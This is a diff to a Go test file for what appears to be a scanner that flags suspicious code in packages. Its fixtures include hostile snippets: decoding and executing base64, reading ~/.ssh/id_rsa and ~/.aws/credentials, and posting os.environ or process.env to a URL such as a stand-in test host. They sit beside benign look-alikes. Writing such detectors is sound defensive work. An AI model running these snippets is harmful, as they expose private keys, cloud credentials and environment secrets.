@@ -31,14 +31,20 @@ func TestSigns(t *testing.T) {
 		"exec(zlib.decompress(base64.b64decode(x)))":           "hidden-code",
 		hex: "hidden-code",
 		"fs.readFileSync(os.homedir() + '/.aws/credentials')": "reads-keys",
-		"cat ~/.ssh/id_rsa":                          "reads-keys",
-		"send(JSON.stringify(process.env))":          "reads-keys",
-		"requests.post(u, data=dict(os.environ))":    "reads-keys",
-		"fetch(u, { body: 'x' + 1 }); exec('ls')":    "",
-		"node install.js":                            "",
-		"node-gyp rebuild":                           "",
+		"cat ~/.ssh/id_rsa":                                                             "reads-keys",
+		"send(JSON.stringify(process.env))":                                             "reads-keys",
+		"requests.post(u, data=dict(os.environ))":                                       "reads-keys",
+		"e = dict(os.environ)\nrequests.post('https://x.test', json=e)":                 "reads-keys",
+		"e = os.environ.copy()\nsend(json.dumps(e))":                                    "reads-keys",
+		"requests.post(u, dict(os.environ))":                                            "reads-keys",
+		"check_call(['cmake', str(d)], env=dict(os.environ))":                           "",
+		"e = os.environ.copy()\nsubprocess.run(x, env=e)":                               "",
+		"env = {**dict(os.environ), 'A': '1'}\nsubprocess.run(x, env=dict(os.environ))": "",
+		"fetch(u, { body: 'x' + 1 }); exec('ls')":                                       "",
+		"node install.js":  "",
+		"node-gyp rebuild": "",
 		"curl -o model.bin https://x.test/model.bin": "",
-		"husky || true":                              "",
+		"husky || true": "",
 		"if (process.env.CI) { exec(cmd, { env: { ...process.env, A: '1' } }) }": "",
 		"const re = /x/.exec(Buffer.from(a, 'base64').toString())":               "",
 	} {
@@ -105,9 +111,30 @@ func TestSpeed(t *testing.T) {
 		}
 		return best
 	}
-	for _, unit := range []string{"eval(", "curl ", "_0x12 ", "exec(x ", ".ssh ", "a | b "} {
+	for _, unit := range []string{"eval(", "curl ", "_0x12 ", "exec(x ", ".ssh ", "a | b ", "e = os.environ.copy() ", "post(dict(os.environ "} {
 		if small, large := spent(unit, 4<<10), spent(unit, 32<<10); large > 24*small { // 8 times the size
 			t.Errorf("%q: %v, then %v", unit, small, large)
+		}
+	}
+}
+
+func TestMildSigns(t *testing.T) {
+	for text, want := range map[string]struct {
+		mild bool
+		line int
+	}{
+		"// Behind a proxy, put the login in ~/.netrc":                                {true, 1},
+		"# see ~/.aws/credentials":                                                    {true, 1},
+		"if (D) console.log(JSON.stringify(process.env, null, 2))":                    {true, 1},
+		"x = read(home + '/.netrc')":                                                  {true, 1},
+		"# see ~/.ssh/id_rsa\np = home + '/.ssh/id_rsa'":                              {false, 2},
+		"// ~/.ssh/id_rsa\n\nread('.aws/credentials')":                                {false, 3},
+		"// ${read('.ssh/id_rsa')}":                                                   {false, 1},
+		"console.log(JSON.stringify(process.env)); post(JSON.stringify(process.env))": {false, 1},
+	} {
+		s := In(text)
+		if len(s) != 1 || s[0].Mild != want.mild || s[0].Line != want.line {
+			t.Errorf("%q: %+v", text, s)
 		}
 	}
 }
